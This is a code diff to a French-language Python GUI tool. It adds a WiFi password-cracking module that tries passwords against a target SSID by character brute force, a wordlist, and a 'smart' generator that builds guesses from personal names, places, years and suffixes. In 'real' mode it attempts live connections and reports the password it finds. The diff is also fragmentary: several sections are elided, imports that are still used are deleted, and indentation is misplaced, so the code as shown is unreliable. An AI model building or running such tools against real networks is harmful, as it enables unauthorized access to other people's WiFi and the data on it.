@@ -2,14 +2,198 @@ import os
 import subprocess
 import tkinter as tk
 from tkinter import messagebox
-import customtkinter as ctk
-import re
-import itertools
-import string
-import time
-import threading
+from tkinter import filedialog
 
-# Configuration du thème
+# ... (imports remain)
+
+    def show_brute_force_simulator(self):
+        """Interface pour le générateur de combinaisons itertools et Dictionnaire."""
+        self.clear_main_frame("Générateur & Brute Force & Dictionnaire")
+        
+        container = ctk.CTkFrame(self.main_frame)
+        container.pack(pady=20, padx=20, fill="both", expand=True)
+
+        ctk.CTkLabel(container, text="⚙️ Module d'Attaque & Récupération", font=("Inter", 18, "bold")).pack(pady=10)
+        
+        # Target Selection
+        target_frame = ctk.CTkFrame(container, fg_color="transparent")
+        target_frame.pack(pady=10)
+        ctk.CTkLabel(target_frame, text="Cible (SSID):").grid(row=0, column=0, padx=5)
+        self.target_ssid_entry = ctk.CTkEntry(target_frame, placeholder_text="Ex: CANALBOX-XXXX", width=200)
+        self.target_ssid_entry.grid(row=0, column=1, padx=5)
+
+        # Tabs for Mode Selection
+        self.tab_view = ctk.CTkTabview(container, height=150)
+        self.tab_view.pack(pady=10, padx=20, fill="x")
+        
+        tab_gen = self.tab_view.add("Générateur (Brute Force)")
+        tab_dict = self.tab_view.add("Dictionnaire (Wordlist)")
+        tab_smart = self.tab_view.add("Ciblé (Smart)")
+        
+        # --- TAB 1: GENERATOR ---
+        ctk.CTkLabel(tab_gen, text="Paramètres de génération :", font=("Inter", 12, "bold")).pack(pady=5)
+# ... (existing generator UI) ...
+
+        # --- TAB 2: DICTIONARY ---
+        ctk.CTkLabel(tab_dict, text="Fichier de mots de passe (.txt) :", font=("Inter", 12, "bold")).pack(pady=5)
+# ... (existing dictionary UI) ...
+
+        # --- TAB 3: SMART TARGETED ---
+        ctk.CTkLabel(tab_smart, text="Générateur Intelligent (Contexte Local)", font=("Inter", 12, "bold")).pack(pady=5)
+        
+        # Keywords
+        smart_frame = ctk.CTkFrame(tab_smart, fg_color="transparent")
+        smart_frame.pack(pady=2)
+        ctk.CTkLabel(smart_frame, text="Mots-clés (séparés par virgule) :").grid(row=0, column=0, sticky="w")
+        self.smart_keywords = ctk.CTkEntry(smart_frame, width=280, placeholder_text="Ex: Kouame, Abidjan, Orange, Maman")
+        self.smart_keywords.grid(row=1, column=0, pady=2)
+        
+        # Years
+        year_frame = ctk.CTkFrame(tab_smart, fg_color="transparent")
+        year_frame.pack(pady=2)
+        ctk.CTkLabel(year_frame, text="Années (De - À) :").grid(row=0, column=0, sticky="w")
+        
+        yf_inner = ctk.CTkFrame(year_frame, fg_color="transparent")
+        yf_inner.grid(row=1, column=0)
+        self.year_start = ctk.CTkEntry(yf_inner, width=60); self.year_start.insert(0, "2020"); self.year_start.pack(side="left", padx=2)
+        ctk.CTkLabel(yf_inner, text="-").pack(side="left")
+        self.year_end = ctk.CTkEntry(yf_inner, width=60); self.year_end.insert(0, "2025"); self.year_end.pack(side="left", padx=2)
+        
+        # Suffixes
+        ctk.CTkLabel(smart_frame, text="Suffixes (séparés par virgule) :").grid(row=2, column=0, sticky="w", pady=(5,0))
+        self.smart_suffixes = ctk.CTkEntry(smart_frame, width=280, placeholder_text="Ex: 123, @, !, 007, CI")
+        self.smart_suffixes.grid(row=3, column=0, pady=2)
+
+        # Common Optimization Settings
+# ... (existing optimization settings) ...
+
+    def start_brute_force(self, real=False):
+        ssid = self.target_ssid_entry.get().strip()
+        if real and not ssid:
+            messagebox.showwarning("Cible manquante", "Veuillez entrer le nom du réseau WiFi (SSID) cible."); return
+
+        mode_selected = self.tab_view.get() 
+        use_dict = "Dictionnaire" in mode_selected
+        use_smart = "Smart" in mode_selected
+        
+        iterator = None
+        total_estim = "?"
+
+        if use_dict:
+            # ... (existing dictionary logic) ...
+            path = self.dict_path_var.get()
+            if not path or not os.path.exists(path):
+                messagebox.showerror("Erreur", "Fichier dictionnaire invalide ou introuvable."); return
+            try:
+                with open(path, 'r', encoding='utf-8', errors='ignore') as f:
+                    words = [line.strip() for line in f if line.strip()]
+                iterator = words
+                total_estim = len(words)
+            except Exception as e:
+                messagebox.showerror("Erreur", f"Lecture du fichier impossible: {e}"); return
+
+        elif use_smart:
+            # --- SMART LOGIC ---
+            keywords = [k.strip() for k in self.smart_keywords.get().split(',') if k.strip()]
+            suffixes = [s.strip() for s in self.smart_suffixes.get().split(',') if s.strip()]
+            try:
+                y_start = int(self.year_start.get())
+                y_end = int(self.year_end.get())
+                years = [str(y) for y in range(y_start, y_end + 1)]
+            except:
+                years = []
+
+            if not keywords:
+                messagebox.showwarning("Info", "Entrez au moins un mot-clé (Prénom, Ville...)"); return
+
+            def smart_generator():
+                # Patterns: Keyword, Keyword+Year, Keyword+Suffix, Keyword+Year+Suffix, Keyword+Suffix+Year
+                for kw in keywords:
+                    # Variations de casse
+                    cases = {kw, kw.lower(), kw.upper(), kw.title()}
+                    for word in cases:
+                        yield word
+                        for y in years:
+                            yield f"{word}{y}"
+                            yield f"{word}@{y}" # Common pattern
+                        for s in suffixes:
+                            yield f"{word}{s}"
+                        for y in years:
+                            for s in suffixes:
+                                yield f"{word}{y}{s}"
+                                yield f"{word}{s}{y}"
+            
+            # Pre-calculate for estimation
+            generated_list = list(smart_generator())
+            # Remove duplicates
+            generated_list = list(dict.fromkeys(generated_list))
+            iterator = generated_list
+            total_estim = len(generated_list)
+
+        else:
+            # ... (existing generator logic) ...
+            chars = ""
+            if self.use_digits.get(): chars += string.digits
+            if self.use_alpha.get(): chars += string.ascii_lowercase
+            if self.use_symbols.get(): chars += string.punctuation
+            try:
+                length = int(self.length_var.get())
+            except:
+                messagebox.showerror("Erreur", "Longueur invalide"); return
+            if not chars:
+                messagebox.showwarning("Prudence", "Sélectionnez au moins un jeu de caractères"); return
+            iterator = itertools.product(chars, repeat=length)
+            total_estim = len(chars) ** length
+
+        self.gen_log.delete("1.0", "end")
+        self.stop_attack = False
+        self.stop_btn.configure(state="normal")
+        self.start_real_btn.configure(state="disabled")
+        self.start_sim_btn.configure(state="disabled")
+        
+        mode_str = "SMART" if use_smart else ("DICTIONNAIRE" if use_dict else "GÉNÉRATEUR")
+        sim_str = "RÉELLE (OPTIMISÉE)" if real else "SIMULÉE"
+        
+        self.log_to_ui(f"▶️ Lancement {mode_str} / {sim_str}\nCible : {ssid if real else 'N/A'}\n")
+        if use_dict or use_smart: self.log_to_ui(f"📚 Liste chargée : ~{total_estim} mots\n")
+        
+        def worker():
+            count = 0
+            start_time = time.time()
+            found = False
+            timeout = self.timeout_slider.get()
+            
+            for item in iterator:
+                if self.stop_attack:
+                    self.log_to_ui("\n❌ Attaque interrompue par l'utilisateur.\n")
+                    break
+
+                if use_dict or use_smart:
+                    pwd = item
+                else:
+                    pwd = "".join(item)
+
+                count += 1
+                # ... (rest of worker loop same as before) ...
+                if real:
+                    self.log_to_ui(f"[{count}] Essai: {pwd} ... ")
+                    if self.attempt_connection(ssid, pwd, timeout):
+                        self.log_to_ui("✅ SUCCÈS !\n")
+                        self.log_to_ui(f"\n🏆 MOT DE PASSE TROUVÉ : {pwd}\n")
+                        self.after(0, lambda p=pwd: messagebox.showinfo("Succès", f"Mot de passe trouvé : {p}"))
+                        found = True
+                        break
+                    else:
+                        self.log_to_ui("❌\n")
+                else:
+                    if count <= 500: 
+                        self.log_to_ui(f"{pwd} ")
+                    elif count % 1000 == 0:
+                        pass
+
+                if count >= 200000 and real and not (use_dict or use_smart):
+                     self.gen_log.insert("end", "\n🛑 Limite de sécurité atteinte.")
+                     break
 ctk.set_appearance_mode("Dark")
 ctk.set_default_color_theme("blue")
 
